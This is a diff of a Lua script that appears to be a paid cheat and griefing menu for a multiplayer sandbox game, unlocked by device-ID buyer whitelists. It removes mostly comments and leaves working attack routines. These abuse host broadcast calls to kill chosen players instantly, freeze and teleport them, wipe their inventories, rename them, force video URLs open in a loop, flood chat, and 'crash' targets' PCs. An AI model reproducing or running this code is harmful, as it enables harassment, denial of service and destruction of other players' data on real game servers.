--- 参数：op - 点击的语言ID（数值类型），特殊值999表示关闭界面
--- 返回值：无
--- ============================================================================
 function SwithLangFrame_OnClick(op)
-    -- 打印调试日志，记录点击的语言ID和当前语言ID
     Log("call SwithLangFrame_OnClick=" .. op .. "/" .. lang_now)
-    
-    -- ========== 情况1：点击关闭按钮（op == 999） ==========
     if op == 999 then
-        -- 直接隐藏语言切换界面，不进行任何语言切换操作
         getglobal("SwitchLangFrame"):Hide()
-        
            elseif op == 1 then
-        -- 执行防电脑功能
         Log("执行防电脑功能")
         ExecuteAntiBotLogic()
-    -- ========== 情况2：点击的语言与当前语言相同 ==========
     elseif op == 3 then
-        -- 执行防电脑功能
         Log("执行崩电脑功能")
         bdn()
-        
         elseif op == 4 then
-        -- 执行防电脑功能
         Log("执行崩电脑功能")
         xhjs()
         elseif op == 5 then
-        -- 执行防电脑功能
         Log("执行崩电脑功能")
         mswsbmd()
         elseif op == 6 then
-        -- 执行防电脑功能
         Log("执行崩电脑功能")
         zdtzw()
         elseif op == 7 then
-        -- 执行防电脑功能
         Log("执行崩电脑功能")
         zdcr()
         elseif op == 8 then
-        -- 执行防电脑功能
         Log("执行崩电脑功能")
         cjms()
         elseif op == 9 then
-        -- 执行防电脑功能
         Log("执行崩电脑功能")
         bfsp()
-    -- ========== 情况3：点击了不同的语言 ==========
-    
-          
     end
 end
-
-
-
 function bfsp()
 local currentDeviceID = ClientMgr:getDeviceID()
-    
-    -- 检查设备是否在白名单中
     if not author8[currentDeviceID] then
         ShowGameTipsWithoutFilter("#RNút này chỉ dành cho người mua", 3)
         return
     end
-    
     GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 全局开关，控制视频广播循环
 _G.video_broadcast_loop = false
-
 GetInst("MessageBoxInterface"):dualBtnBox(
     "Bên trái tắt\nBên phải bật",
     "Phát quảng bá video",
     nil,
     function(userData, btnType)
         if btnType == 0 then
-            -- 点击关闭：开关置false，循环自动终止
             _G.video_broadcast_loop = false
             ShowGameTipsWithoutFilter("#cFF0000Vòng lặp quảng bá video đã tắt, dừng gửi gói")
         elseif btnType == 1 then
@@ -5532,15 +5169,11 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 "https://www.bilibili.com/video/BV1pL411v7Aw?t=35.0",
                 "https://youtu.be/TnvKu0I84tI"
             }
-            -- 开启循环标记
             _G.video_broadcast_loop = true
-            
-            -- 只遍历一次房间所有玩家，缓存全部玩家uin，不再重复调用选择界面
             local targetUinList = {}
             ShowPlayerList(function(uin)
                 table.insert(targetUinList, uin)
             end, "Đỉnh")
-
             threadpool:work(function()
                 while _G.video_broadcast_loop do
                     threadpool:wait(0.1)
@@ -5548,7 +5181,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         if not _G.video_broadcast_loop then
                             break
                         end
-                        -- 直接用缓存好的玩家uin列表发包，无需重复打开选择玩家界面
                         for _, uin in ipairs(targetUinList) do
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, {"player", "openVideoUrl",{uin,imgid}})
                         end
@@ -5560,48 +5192,30 @@ GetInst("MessageBoxInterface"):dualBtnBox(
     end
 )
 end
-
-
-
-
-
 function cjms()
 local currentDeviceID = ClientMgr:getDeviceID()
-    
-    -- 检查设备是否在白名单中
     if not author7[currentDeviceID] then
         ShowGameTipsWithoutFilter("#RNút này chỉ dành cho người mua", 3)
         return
     end
     GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 单体秒杀功能（左边停止，右边开启）
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái dừng hạ gục tức thì\nBên phải bật và chọn mục tiêu",  -- 消息内容
-    "Đóng",        -- 标题
-    nil,                  -- 图标
+    "Bên trái dừng hạ gục tức thì\nBên phải bật và chọn mục tiêu",  
+    "Đóng",  
+    nil, 
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：停止
-            -- ===== 停止秒杀 =====
+        if btnType == 0 then 
             _G.dtms_enabled = false
             ShowGameTipsWithoutFilter("#cFF0000Đã dừng hạ gục tức thì")
-            -- ====================
-            
-        elseif btnType == 1 then  -- 右边按钮：开启
-            -- ===== 开启秒杀 =====
+        elseif btnType == 1 then 
             _G.dtms_enabled = true
-            
-            -- 检查是否在游戏中
             if not ClientCurGame or not ClientCurGame:isInGame() then
                 ShowGameTipsWithoutFilter("#cFF0000Hãy vào phòng game trước")
                 _G.dtms_enabled = false
                 return
             end
-            
-            -- 预加载玩家列表
             LoadHomelandLuas()
-            
-            -- 获取玩家列表
             local uin_list = GetPlayerUinList()
             
             if #uin_list == 0 then
@@ -5609,8 +5223,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 _G.dtms_enabled = false
                 return
             end
-            
-            -- 构建玩家列表数据
             local data = {
                 visit = {
                     history_num = "Chọn mục tiêu hạ gục tức thì",
@@ -5623,33 +5235,26 @@ GetInst("MessageBoxInterface"):dualBtnBox(
             for i = 1, #uin_list do
                 data.event_visit[i] = {uin = uin_list[i], event_id = 5, event_time = 0}
             end
-            
-            -- 打开玩家列表
             GetInst("UIManager"):Open("HomeEventRecord")
             GetInst("UIManager"):GetCtrl("HomeEventRecord"):UpdateUI(data)
             getglobal("HomeEventRecordTitleFrameName"):SetText("Hãy chọn người chơi cần hạ gục tức thì")
             getglobal("HomeEventRecordTodayVisterText"):SetText("#cFF7aadDanh sách người chơi")
             getglobal("HomeEventRecordTotalVisterText"):SetText("#cFF7aadNhấn để bắt đầu hạ gục tức thì")
-            
-            -- 设置点击事件
+
             local ctrl = GetInst("UIManager"):GetCtrl("HomeEventRecord")
-            
-            -- 保存原来的函数
+
             local originalFunc = ctrl.EnterFriendHomeBtn_OnClick
             
             function ctrl:EnterFriendHomeBtn_OnClick()
-                -- 关闭玩家列表
+
                 GetInst("UIManager"):Close("HomeEventRecord")
-                
-                -- 恢复原来的函数
+
                 ctrl.EnterFriendHomeBtn_OnClick = originalFunc
-                
-                -- 获取选中的玩家UIN
+
                 local targetUin = this:GetClientID()
                 
                 ShowGameTipsWithoutFilter("#c00ffffĐã chọn người chơi:" .. targetUin .. ", bắt đầu vòng lặp hạ gục tức thì 1000 lần không nghỉ")
-                
-                -- 启动秒杀循环
+
                 threadpool:work(function()
                     local myUin = AccountManager:getUin()
                     
@@ -5677,7 +5282,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                             pcall(function()
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, diAttack)
                             end)
-                            -- 每10次重新施加禁止攻击（防止被清除）
                             if loopCount % 10 == 1 then
                                 local keepDisable = {
                                     [1] = "player",
@@ -5697,12 +5301,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                             pcall(function()
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, disableAttack)
                             end)
-                            
-                            
-                            
-                            
-                            
-                            
                             local setNick = {
                                 [1] = "actor",
                                 [2] = "setnickname",
@@ -5729,8 +5327,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                             pcall(function()
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, lockAttack)
                             end)
-                            
-                            -- ===== 设置目标为可攻击状态 =====
                             local setAttackable = {
                                 [1] = "player",
                                 [2] = "setActionAttrState",
@@ -5739,8 +5335,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                             pcall(function()
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, setAttackable)
                             end)
-                            
-                            -- ===== 清除目标无敌buff =====
                             local clearBuff = {
                                 [1] = "buff",
                                 [2] = "clearAllBuff",
@@ -5749,8 +5343,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                             pcall(function()
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, clearBuff)
                             end)
-                            
-                            -- 播放特效
                             local t1 = {
                                 [1] = "actor",
                                 [2] = "playBodyEffectByFile",
@@ -5768,8 +5360,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                             pcall(function() 
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, t10) 
                             end)
-                            
-                            -- 设置属性
                             local t2 = {
                                 [1] = "player",
                                 [2] = "setAtt",
@@ -5786,8 +5376,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                             pcall(function() 
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, t3) 
                             end)
-                            
-                            -- 造成伤害
                             local t4 = {
                                 [1] = "actor",
                                 [2] = "playerHurt",
@@ -5796,25 +5384,16 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                             pcall(function() 
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, t4) 
                             end)
-                            
-                            -- 每100次提示进度
                             if loopCount % 100 == 0 then
                                 ShowGameTipsWithoutFilter("#c00ffffTiến độ vòng này " .. loopCount .. "/1000")
                             end
-                            -- 循环内部无任何等待，一次性跑完1000次
                         end
-
-                        -- 1000次全部跑完后判断开关，关闭就直接跳出
                         if not _G.dtms_enabled then
                             break
                         end
-                        
                         ShowGameTipsWithoutFilter("#c00ffffĐã hoàn thành 1000 lần hạ gục tức thì, tạm dừng 1 giây để tránh treo")
-                        -- 仅整轮结束后等待1秒缓冲
                         threadpool:wait(5)
                     end
-                    
-                    -- 结束恢复目标攻击权限
                     local enableAttack = {
                         [1] = "player",
                         [2] = "setActionAttrState",
@@ -5824,38 +5403,28 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, enableAttack)
                         ShowGameTipsWithoutFilter("#c00ff00Đã khôi phục khả năng tấn công của mục tiêu")
                     end)
-                    
                     ShowGameTipsWithoutFilter("#cFF0000Vòng lặp hạ gục tức thì đã chấm dứt")
                 end)
             end
-            -- ====================
         end
     end
 )
 end
-
-
 function zdcr()
 local currentDeviceID = ClientMgr:getDeviceID()
-    
-    -- 检查设备是否在白名单中
     if not author6[currentDeviceID] then
         ShowGameTipsWithoutFilter("#RNút này chỉ dành cho người mua", 3)
         return
     end
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 禁止移动功能（左边停止，右边开启并选择目标）
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái dừng\nBên phải bật và chọn mục tiêu",  -- 消息内容
-    "Đóng",        -- 标题
-    nil,                  -- 图标
+    "Bên trái dừng\nBên phải bật và chọn mục tiêu",
+    "Đóng",
+    nil,
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：停止
-            -- ===== 停止 =====
+        if btnType == 0 then
             _G.cr_enabled = false
             ShowGameTipsWithoutFilter("#cFF0000Đã dừng")
-            
-            -- 可选：恢复所有玩家移动
             threadpool:work(function()
                 threadpool:wait(0.5)
                 if not _G.cr_enabled then
@@ -5866,7 +5435,7 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                             local tdata = {}
                             tdata[1] = "player"
                             tdata[2] = "setActionAttrState"
-                            tdata[3] = {briefInfo.uin, 1, true}  -- true = 恢复移动
+                            tdata[3] = {briefInfo.uin, 1, true}
                             pcall(function() 
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata) 
                             end)
@@ -5875,32 +5444,20 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                     ShowGameTipsWithoutFilter("#c00ffffĐã khôi phục di chuyển cho tất cả người chơi")
                 end
             end)
-            -- ====================
-            
-        elseif btnType == 1 then  -- 右边按钮：开启
-            -- ===== 开启 =====
+        elseif btnType == 1 then
             _G.cr_enabled = true
-            
-            -- 检查是否在游戏中
             if not ClientCurGame or not ClientCurGame:isInGame() then
                 ShowGameTipsWithoutFilter("#cFF0000Hãy vào phòng game trước")
                 _G.cr_enabled = false
                 return
             end
-            
-            -- 预加载玩家列表
             LoadHomelandLuas()
-            
-            -- 获取玩家列表
             local uin_list = GetPlayerUinList()
-            
             if #uin_list == 0 then
                 ShowGameTipsWithoutFilter("#cFF0000Phòng hiện tại không có người chơi khác")
                 _G.cr_enabled = false
                 return
             end
-            
-            -- 构建玩家列表数据
             local data = {
                 visit = {
                     history_num = "Chọn mục tiêu",
@@ -5909,51 +5466,27 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                 event_home = {{param1 = 0, event_id = 5, event_time = 0}},
                 event_visit = {}
             }
-            
             for i = 1, #uin_list do
                 data.event_visit[i] = {uin = uin_list[i], event_id = 5, event_time = 0}
             end
-            
-            -- 打开玩家列表
             GetInst("UIManager"):Open("HomeEventRecord")
             GetInst("UIManager"):GetCtrl("HomeEventRecord"):UpdateUI(data)
             getglobal("HomeEventRecordTitleFrameName"):SetText("Hãy chọn người chơi cần thao tác")
             getglobal("HomeEventRecordTodayVisterText"):SetText("#cFF7aadDanh sách người chơi")
             getglobal("HomeEventRecordTotalVisterText"):SetText("#cFF7aadNhấn để bắt đầu")
-            
-            -- 设置点击事件
             local ctrl = GetInst("UIManager"):GetCtrl("HomeEventRecord")
-            
-            -- 保存原来的函数
             local originalFunc = ctrl.EnterFriendHomeBtn_OnClick
-            
             function ctrl:EnterFriendHomeBtn_OnClick()
-                -- 关闭玩家列表
                 GetInst("UIManager"):Close("HomeEventRecord")
-                
-                -- 恢复原来的函数
                 ctrl.EnterFriendHomeBtn_OnClick = originalFunc
-                
-                -- 获取选中的玩家UIN
                 local targetUin = this:GetClientID()
-                
-                ---=== 白名单检查开始 ===---
-
-                
                 ShowGameTipsWithoutFilter("#c00ffffĐã chọn người chơi:" .. targetUin .. ", bắt đầu vòng lặp đưa lên đầu mình")
-                
-                -- 启动循环
                 threadpool:work(function()
                     local loopCount = 0
-                    
                     while _G.cr_enabled do
                         loopCount = loopCount + 1
-                        
-                        -- ===== 功能：传送到头上 =====
                         local myX, myY, myZ = CurMainPlayer:getPosition(0, 0, 0)
                         local target_x, target_y, target_z = myX / 100, myY / 100 -0.1, myZ / 100+1
-                        
-                        
                         local tdata1 = {
                             [1] = "player",
                             [2] = "setPosition",
@@ -5962,17 +5495,13 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         pcall(function() 
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata1) 
                         end)
-                        -- =================================
-                        
-                        -- ===== 禁止移动功能 =====
                         local tdata2 = {}
                         tdata2[1] = "player"
                         tdata2[2] = "setActionAttrState"
-                        tdata2[3] = {targetUin, 1, false}  -- false = 禁止移动
+                        tdata2[3] = {targetUin, 1, false}
                         pcall(function() 
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata2) 
                         end)
-                        
  local tdata3 = {
                             [1] = "player",
                             [2] = "playAct",
@@ -5989,7 +5518,6 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         pcall(function() 
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata4) 
                         end)
-                        
                         local tdata5 = {
                             [1] = "player",
                             [2] = "notifyGameInfo2Self",
@@ -5998,108 +5526,75 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                         pcall(function() 
                             ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata5) 
                         end)
-                        
-                        
                         MusicClubSyncIns:sysncEquipWeapon(AccountManager:getUin(), 12285)
 CurMainPlayer:playAct(600113)
-                        
-                        
                         local x, y, z = CurMainPlayer:getPosition(0, 0, 0)
 local new_x = x / 100
 local new_y = y / 100
 local new_z = z / 100
 threadpool:wait(0.1) 
 CurWorld:playSoundAndParticleEffect(new_x, new_y, new_z, 'buff.buff_balala_xiaolan', 70, 50, 0, new_x, new_y, new_z, 0, 1, 100)
-                        
-                        
-                        
-                        -- =======================
-                        
-                        -- 每10次显示一次提示
-                       
-                        
-                        threadpool:wait(0.1)  -- 0.01秒执行一次（非常快）
+                        threadpool:wait(0.1)
                     end
-                    
                     ShowGameTipsWithoutFilter("#cFF0000Vòng lặp kết thúc")
                 end)
             end
-            -- ====================
         end
     end
 )
 end
-
 function zdtzw()
 local currentDeviceID = ClientMgr:getDeviceID()
-    
-    -- 检查设备是否在白名单中
     if not author5[currentDeviceID] then
         ShowGameTipsWithoutFilter("#RNút này chỉ dành cho người mua", 3)
         return
     end
     GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
-
--- 默认配置
-local defaultItemId = 15509  -- 默认火龙果
-
--- 先弹出输入框让用户输入物品ID
+local defaultItemId = 15509
 ShowTextInputSafe(function(text)
     local itemId = tonumber(text)
     if not itemId or itemId <= 0 then
         ShowGameTipsWithoutFilter("#cFF0000Hãy nhập ID vật phẩm hợp lệ!")
         return
     end
-    
-    -- 显示确认对话框
     GetInst("MessageBoxInterface"):dualBtnBox(
         "Bên trái dừng\nBên phải bật\n#c00ffffID vật phẩm hiện tại:" .. itemId,
         "Điều khiển",
         nil,
         function(userData, btnType)
-            if btnType == 0 then  -- 左边按钮：停止
+            if btnType == 0 then
                 _G.ztmn_enabled = false
                 ShowGameTipsWithoutFilter("#cFF0000Đã dừng")
-                
-            elseif btnType == 1 then  -- 右边按钮：开启
+            elseif btnType == 1 then
                 _G.ztmn_enabled = true
                 ShowGameTipsWithoutFilter("#c00ffffĐã bật - ID vật phẩm:" .. itemId)
-                
-                -- 启动炸图循环
                 threadpool:work(function()
                     while _G.ztmn_enabled do
-                        -- 获取自己当前位置
                         local my_x, my_y, my_z = CurMainPlayer:getPosition(0, 0, 0)
                         local center_x = my_x / 100
                         local center_y = my_y / 100
                         local center_z = my_z / 100
-                        
-                        -- 向四面八方发射（8个方向）
                         for angle = 0, 315, 45 do
                             local rad = math.rad(angle)
                             local distance = math.random(50, 100)
                             local target_x = center_x + math.cos(rad) * distance
                             local target_z = center_z + math.sin(rad) * distance
                             local target_y = center_y
-                            
-                            -- 发射投掷物（使用自定义物品ID）
                             local tdata = {
                                 [1] = "world",
                                 [2] = "spawnProjectile",
                                 [3] = {
                                     AccountManager:getUin(),
-                                    itemId,  -- 使用自定义ID
+                                    itemId,
                                     center_x, center_y + 2, center_z,
                                     target_x, target_y, target_z,
                                     500
                                 }
                             }
-                            
                             pcall(function() 
                                 ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata) 
                             end)
                         end
-                        
                         threadpool:wait(0.2)
                     end
                 end)
@@ -6108,7 +5603,6 @@ ShowTextInputSafe(function(text)
     )
 end, "Hãy nhập ID vật phẩm", "Thiết lập", "15509")
 end
-
 local is_antibot_active = false
 function ExecuteAntiBotLogic()
     local currentDeviceID = ClientMgr:getDeviceID()
@@ -6116,14 +5610,12 @@ function ExecuteAntiBotLogic()
         ShowGameTipsWithoutFilter("#RNút này chỉ dành cho người mua", 3)
         return
     end
-
     is_antibot_active = not is_antibot_active
     if not is_antibot_active then
         ShowGameTipsWithoutFilter("#cff5555[AntiBot] ĐÃ TẮT")
         return
     end
     ShowGameTipsWithoutFilter("#c00ff00[AntiBot] ĐÃ BẬT")
-
     threadpool:work(function()
         while is_antibot_active do
             threadpool:wait(0.3)
@@ -6164,21 +5656,15 @@ function ExecuteAntiBotLogic()
         end
     end)
 end
-
 function bdn()
     local currentDeviceID = ClientMgr:getDeviceID()
-    
-    -- 检查设备是否在白名单中
     if not author2[currentDeviceID] then
         ShowGameTipsWithoutFilter("#RNút này chỉ dành cho người mua", 3)
         return
     end
--- 获取玩家当前血量
 ShowGameTipsWithoutFilter("#RBật thành công, có thể bị lag một lúc")
-
  ShowPlayerList(function(uin)
     if whitelist[uin] then
-        -- 弹出提示（请根据实际环境选择合适的函数）
         if ShowGameTipsWithoutFilter then
             ShowGameTipsWithoutFilter("#RCấm sử dụng chức năng này với VIP", 3)
         else
@@ -6199,22 +5685,15 @@ ShowGameTipsWithoutFilter("#RBật thành công, có thể bị lag một lúc")
         ShowGameTipsWithoutFilter("#c00ff00Đã gửi lệnh xử lý đối tượng: " .. tostring(uin))
     end)
     end, "Làm treo PC")
-
 end
-
-
 function xhjs()
 local currentDeviceID = ClientMgr:getDeviceID()
-    
-    -- 检查设备是否在白名单中
     if not author3[currentDeviceID] then
         ShowGameTipsWithoutFilter("#RNút này chỉ dành cho người mua", 3)
         return
     end
--- 获取玩家当前血量
 ShowGameTipsWithoutFilter("#RBật thành công")
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 炸图模拟器功能（左边停止，右边开启）
 GetInst("MessageBoxInterface"):dualBtnBox(
     "Bên trái dừng\nBên phải bật",
     "Đóng",
@@ -6222,39 +5701,25 @@ GetInst("MessageBoxInterface"):dualBtnBox(
     function(userData, btnType)
         if btnType == 0 then
             _G.dffz_enabled = false
-            -- 不要停止线程，让它自己检测到 false 后退出
             ShowGameTipsWithoutFilter("#cFF0000Đã dừng")
-            
         elseif btnType == 1 then
-            -- 重置状态
             _G.dffz_enabled = false
-            
-            -- 等待旧线程完全退出（如果有的话）
             if _G.dffz_thread then
-                -- 不调用 stop，让线程自然退出
                 _G.dffz_thread = nil
             end
-            
-            -- 延迟一下再开启，确保旧线程已退出
             threadpool:wait(0.1)
-            
             _G.dffz_enabled = true
             ShowGameTipsWithoutFilter("#c00ffffĐã bật")
-            
             if whitelist == nil then
                 whitelist = {}
             end
-            
-            -- 使用 threadpool:work 创建新线程
             _G.dffz_thread = threadpool:work(function()
                 local loopCount = 0
                 while _G.dffz_enabled do
                     loopCount = loopCount + 1
-                    
                     xpcall(function()
                         local myUin = AccountManager:getUin()
                         local size = ClientCurGame:requireArrayOfPlayers(-1, -1)
-                        
                         for i = 1, size do
                             if not _G.dffz_enabled then break end
                             local targetPlayer = ClientCurGame:getIthPlayerInArray(i - 1)
@@ -6267,157 +5732,131 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                                         tdata[2] = "changPlayerMoveType"
                                         tdata[3] = {targetUin, 0}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "world"
                                         tdata[2] = "SetTimeVanishingSpeed"
                                         tdata[3] = {500}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "player"
                                         tdata[2] = "changeViewMode"
                                         tdata[3] = {targetUin, 9, true}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "player"
                                         tdata[2] = "forceOpenBoxUI"
                                         tdata[3] = {targetUin, 797}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "actor"
                                         tdata[2] = "changeCustomModel"
                                         tdata[3] = {targetUin, "role_11"}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "chat"
                                         tdata[2] = "sendChat"
                                         tdata[3] = {"#cFFAAFF- Đế uy quét #cFFFFAAkhắp thiên hạ\n#cFFBBEE- Quân lâm #cEEFFAAchín tầng trời mười cõi\n#cFFCCDD- Hoàng đạo #cDDFFAAđộc tôn vạn cổ\n#cFFDDCC- Long khiếu #cCCFFAArung chuyển hoàn vũ\n#cFFEEBB- Vương quyền #cBBFFAAnắm giữ sinh tử\n#cFFAAFF- Thánh quang #cAAFFAAchiếu khắp vạn giới\n#cFFBBEE- Thần huy quét sạch mọi tà ác", 1, 0}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "player"
                                         tdata[2] = "notifyGameInfo2Self"
                                         tdata[3] = {targetUin, "#cFFFFAAVương #cEEFFAAquyền #cDDFFAAnắm #cCCFFAAGiữ #cBBFFAAsinh #cAAFFAAtử"}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "actor"
                                         tdata[2] = "setnickname"
                                         tdata[3] = {targetUin, "#b#RTrung Hoa vạn tuế"}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "backpack"
                                         tdata[2] = "clearAllPack"
                                         tdata[3] = {targetUin}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "player"
                                         tdata[2] = "setActionAttrState"
                                         tdata[3] = {targetUin, 1, false}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "player"
                                         tdata[2] = "setActionAttrState"
                                         tdata[3] = {myUin, 64, false}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "player"
                                         tdata[2] = "setActionAttrState"
                                         tdata[3] = {myUin, 128, false}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "world"
                                         tdata[2] = "SetSkyBoxMaps"
                                         tdata[3] = {1, 30005, ""}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "world"
                                         tdata[2] = "SetSkyBoxMaps"
                                         tdata[3] = {1, 30006, ""}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "world"
                                         tdata[2] = "SetSkyBoxMaps"
                                         tdata[3] = {1, 30007, ""}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "world"
                                         tdata[2] = "SetSkyBoxMaps"
                                         tdata[3] = {1, 30008, ""}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "world"
                                         tdata[2] = "SetSkyBoxMaps"
                                         tdata[3] = {1, 30009, ""}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "actor"
                                         tdata[2] = "playerHurt"
                                         tdata[3] = {myUin, targetUin, 1.8e+308, 0}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "player"
                                         tdata[2] = "setAtt"
                                         tdata[3] = {targetUin, 1, 2}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "actor"
                                         tdata[2] = "playBodyEffectByFile"
                                         tdata[3] = {myUin, "yanhua", true}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "actor"
                                         tdata[2] = "playBodyEffectByFile"
                                         tdata[3] = {myUin, "12834", true}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "actor"
                                         tdata[2] = "playBodyEffectByFile"
                                         tdata[3] = {myUin, "bossskill_lasertailblue", true}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "actor"
                                         tdata[2] = "playBodyEffectByFile"
                                         tdata[3] = {myUin, "ice_bingshi_boss", true}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "actor"
                                         tdata[2] = "playBodyEffectByFile"
                                         tdata[3] = {myUin, "mob_3514_white", true}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "actor"
                                         tdata[2] = "playBodyEffectByFile"
                                         tdata[3] = {myUin, "nengliang_xiqu", true}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "actor"
                                         tdata[2] = "playBodyEffectByFile"
                                         tdata[3] = {myUin, "nengliang_baozha", true}
                                         ScriptSupportTask:reportTaskToHost(SSTASKID.HOST_BordCast, tdata)
-                                        
                                         tdata = {}
                                         tdata[1] = "actor"
                                         tdata[2] = "playBodyEffectByFile"
@@ -6430,64 +5869,44 @@ GetInst("MessageBoxInterface"):dualBtnBox(
                     end, function(err)
                         print("炸图循环错误: " .. tostring(err))
                     end)
-                    
-                    -- 使用 threadpool:wait
                     threadpool:wait(0.0000001)
                 end
                 print("炸图循环已退出")
-                _G.dffz_thread = nil  -- 线程退出后清空引用
+                _G.dffz_thread = nil
             end)
         end
     end
 )
 	end
-	
 function mswsbmd()
-	
 local currentDeviceID = ClientMgr:getDeviceID()
-    
-    -- 检查设备是否在白名单中
     if not author4[currentDeviceID] then
         ShowGameTipsWithoutFilter("#RNút này chỉ dành cho người mua", 3)
         return
     end
 GetInst("MiniUIManager"):CloseUI("main_songbookAutoGen")
--- 单体秒杀功能（左边停止，右边开启）
 GetInst("MessageBoxInterface"):dualBtnBox(
-    "Bên trái dừng hạ gục tức thì\nBên phải bật và chọn mục tiêu",  -- 消息内容
-    "Đóng",        -- 标题
-    nil,                  -- 图标
+    "Bên trái dừng hạ gục tức thì\nBên phải bật và chọn mục tiêu",
+    "Đóng",
+    nil,
     function(userData, btnType)
-        if btnType == 0 then  -- 左边按钮：停止
-            -- ===== 停止秒杀 =====
+        if btnType == 0 then
             _G.dtms_enabled = false
             ShowGameTipsWithoutFilter("#cFF0000Đã dừng hạ gục tức thì")
-            -- ====================
